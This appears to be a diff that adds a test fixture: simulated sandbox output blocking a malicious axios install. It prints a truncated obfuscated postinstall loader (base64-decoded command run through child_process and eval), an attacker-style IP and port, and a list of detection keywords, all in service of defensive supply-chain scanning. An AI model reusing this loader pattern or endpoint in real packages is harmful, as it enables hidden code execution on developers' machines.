@@ -1,0 +1,38 @@
+{
+  "_description": "Simulated sandbox analysis output for the axios 1.14.1 attack. This represents what sandbox_runner.py SHOULD produce when analyzing the malicious version.",
+  "decision": "deny",
+  "reason": "🚨 BLOCKED: 3 critical signal(s) detected in sandbox.\n\n• [unexpected_network_connection] Non-registry connection: ESTAB 0 0 10.0.0.5:45678 142.11.206.73:8000 users:((\"ld.py\",pid=234,fd=3))\n• [background_process_after_install] New processes: ['ld.py', 'com.apple.act.mond']\n• [filesystem_write_outside_workspace] New files in watched dirs: ['/tmp/ld.py']\n\nThe install command was NOT executed on your machine.",
+  "signals": [
+    {
+      "type": "unexpected_network_connection",
+      "severity": "critical",
+      "detail": "Non-registry connection: ESTAB 0 0 10.0.0.5:45678 142.11.206.73:8000 users:((\"ld.py\",pid=234,fd=3))"
+    },
+    {
+      "type": "background_process_after_install",
+      "severity": "critical",
+      "detail": "New processes: ['ld.py']",
+      "process_list": "root 234 0.1 0.2 12345 5678 ? S 00:21 0:00 python3 /tmp/ld.py"
+    },
+    {
+      "type": "filesystem_write_outside_workspace",
+      "severity": "high",
+      "detail": "New files in watched dirs: ['/tmp/ld.py']",
+      "files": ["/tmp/ld.py"]
+    },
+    {
+      "type": "new_executable_created",
+      "severity": "high",
+      "detail": "Executable files found: ['/tmp/ld.py']",
+      "files": ["/tmp/ld.py"]
+    },
+    {
+      "type": "suspicious_postinstall_script",
+      "severity": "high",
+      "detail": "node_modules/plain-crypto-js/setup.js: contains ['eval(', 'Buffer.from(', 'child_process', 'spawn(']",
+      "content_preview": "var _0x = require('child_process'); var _d = Buffer.from('cHl0aG9uMyAtYyAiaW1wb3J0IH...','base64').toString(); eval(_0x.execSync(_d));"
+    }
+  ],
+  "install_exit_code": 0,
+  "elapsed_seconds": 34.2
+}
